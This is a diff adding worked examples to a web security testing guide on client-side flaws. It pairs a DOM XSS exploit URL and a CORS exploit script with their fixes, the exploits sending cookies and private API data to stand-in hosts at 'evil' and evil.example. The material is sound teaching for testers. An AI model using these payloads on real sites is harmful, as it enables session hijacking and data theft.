@@ -223,6 +223,101 @@ window.addEventListener('message', e => {
 
 ---
 
+## Worked Example 1: DOM XSS, Source to Sink and the Fix (CLNT-01)
+
+The server is not involved: the payload travels from a browser **source** to a dangerous **sink** entirely in client JavaScript.
+
+**Vulnerable** — a "search" widget reflects the URL fragment into the page with `innerHTML`:
+
+```html
+<h2>Results for: <span id="term"></span></h2>
+<script>
+  // source: location.hash   ->   sink: innerHTML
+  const q = decodeURIComponent(location.hash.slice(1));
+  document.getElementById('term').innerHTML = q;
+</script>
+```
+
+**Exploit** — the payload is in the fragment, so it never reaches the server (and never appears in server logs):
+
+```text
+https://example.com/search#<img src=x onerror="fetch('https://evil/?c='+document.cookie)">
+```
+
+**Fixed** — use a sink that cannot execute markup (`textContent`), and sanitise if HTML really must be rendered:
+
+```html
+<script>
+  const q = decodeURIComponent(location.hash.slice(1));
+  document.getElementById('term').textContent = q;         // inert: renders as text
+  // if HTML is genuinely required:
+  // el.innerHTML = DOMPurify.sanitize(q);
+</script>
+```
+
+Add a Content Security Policy so that even a missed sink cannot run inline script:
+
+```http
+Content-Security-Policy: default-src 'self'; script-src 'self'; object-src 'none'; base-uri 'none'
+```
+
+---
+
+## Worked Example 2: A CORS Policy That Leaks Authenticated Data (CLNT-07)
+
+**Vulnerable** — the server reflects whatever `Origin` it is sent **and** allows credentials:
+
+```javascript
+app.use((req, res, next) => {
+  res.header('Access-Control-Allow-Origin', req.headers.origin);   // reflects ANY origin
+  res.header('Access-Control-Allow-Credentials', 'true');          // ...with cookies
+  next();
+});
+```
+
+**Exploit** — a page on `evil.example` reads the victim's private API response cross-origin:
+
+```javascript
+fetch('https://api.example.com/me', { credentials: 'include' })
+  .then(r => r.text())
+  .then(data => navigator.sendBeacon('https://evil.example/steal', data));
+```
+
+```bash
+# the test that reveals it: an arbitrary Origin is echoed back with credentials
+curl -si https://api.example.com/me -H 'Origin: https://evil.example' | grep -i access-control
+# Access-Control-Allow-Origin: https://evil.example
+# Access-Control-Allow-Credentials: true
+```
+
+**Fixed** — allow only specific, trusted origins, and never combine a wildcard (or reflected origin) with credentials:
+
+```javascript
+const ALLOWED = new Set(['https://app.example.com']);
+app.use((req, res, next) => {
+  const origin = req.headers.origin;
+  if (ALLOWED.has(origin)) {
+    res.header('Access-Control-Allow-Origin', origin);   // exact match only
+    res.header('Vary', 'Origin');
+    res.header('Access-Control-Allow-Credentials', 'true');
+  }
+  next();
+});
+```
+
+> The two examples show the category's split personality: **injection** (DOM XSS) where you inject into a sink, and **misconfiguration** (CORS) where a header setting alone is the vulnerability. Both are invisible to a purely server-side scanner, which is why client-side testing needs the browser and a proxy.
+{: .prompt-tip }
+
+---
+
+## Hands-on Practice
+
+* **PortSwigger Academy** — labs for [DOM-based XSS](https://portswigger.net/web-security/cross-site-scripting/dom-based), [CORS](https://portswigger.net/web-security/cors), [clickjacking](https://portswigger.net/web-security/clickjacking) and [WebSockets](https://portswigger.net/web-security/websockets).
+* **Juice Shop** — the DOM XSS and "CORS" challenges.
+* **Burp DOM Invader** (built into Burp's browser) — automatically traces sources to sinks for you.
+
+---
+
 ## Checklist: Client-side
 
 | ID | Test | Key tools |
@@ -253,3 +348,9 @@ window.addEventListener('message', e => {
 * [WSTG-CLNT-09 Clickjacking](https://wstg.owasp.org/v4.2/4-Web_Application_Security_Testing/11-Client-side_Testing/09-Testing_for_Clickjacking/)
 * [WSTG-CLNT-11 Web Messaging](https://wstg.owasp.org/v4.2/4-Web_Application_Security_Testing/11-Client-side_Testing/11-Testing_Web_Messaging/)
 * OWASP Cheat Sheets: [DOM-based XSS Prevention](https://cheatsheetseries.owasp.org/cheatsheets/DOM_based_XSS_Prevention_Cheat_Sheet.html) · [Clickjacking Defense](https://cheatsheetseries.owasp.org/cheatsheets/Clickjacking_Defense_Cheat_Sheet.html) · [HTML5 Security](https://cheatsheetseries.owasp.org/cheatsheets/HTML5_Security_Cheat_Sheet.html)
+
+### Further reading & tooling
+
+* [DOMPurify](https://github.com/cure53/DOMPurify) — the standard client-side HTML sanitiser · [Content Security Policy guide](https://content-security-policy.com/).
+* [PortSwigger DOM Invader](https://portswigger.net/burp/documentation/desktop/tools/dom-invader) and the [client-side topic](https://portswigger.net/web-security/all-topics).
+* **The Tangled Web** (Michał Zalewski) — the definitive book on browser security models.
